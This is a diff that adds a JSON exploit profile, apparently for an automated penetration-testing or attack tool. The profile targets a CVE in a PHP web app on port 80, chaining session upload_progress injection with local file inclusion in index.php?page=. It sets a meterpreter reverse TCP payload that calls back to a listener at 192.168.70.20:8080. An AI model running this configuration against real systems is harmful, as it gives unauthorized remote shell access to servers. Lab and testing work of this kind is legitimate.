@@ -1,0 +1,23 @@
+{
+  "id": "php2shell_80",
+  "name": "PHP2Shell CVE-2026-109618 (porta 80)",
+  "port": 80,
+  "service_keywords": "http apache php session upload_progress lfi local file inclusion index.php page",
+  "service_desc": "an Apache/PHP web app with an LFI in index.php?page= and PHP session.upload_progress enabled",
+  "module": "exploit/multi/http/php2shell_chain_a_session_lfi",
+  "strategy": "exploit_cve",
+  "payload": "php/meterpreter_reverse_tcp",
+  "cve": "CVE-2026-109618",
+  "note": "Pre-auth RCE chain A (session injection + LFI).",
+  "options": {
+    "INJECT_PATH": "/index.php",
+    "LFI_PARAM": "page",
+    "LFI_PATH": "/index.php",
+    "SESSION_PATH": "/var/lib/php/sessions",
+    "SRVHOST": "192.168.70.20",
+    "SRVPORT": "8080",
+    "TARGETURI": "/"
+  },
+  "provisioned": false,
+  "updated": "2026-12-13T18:06:19"
+}
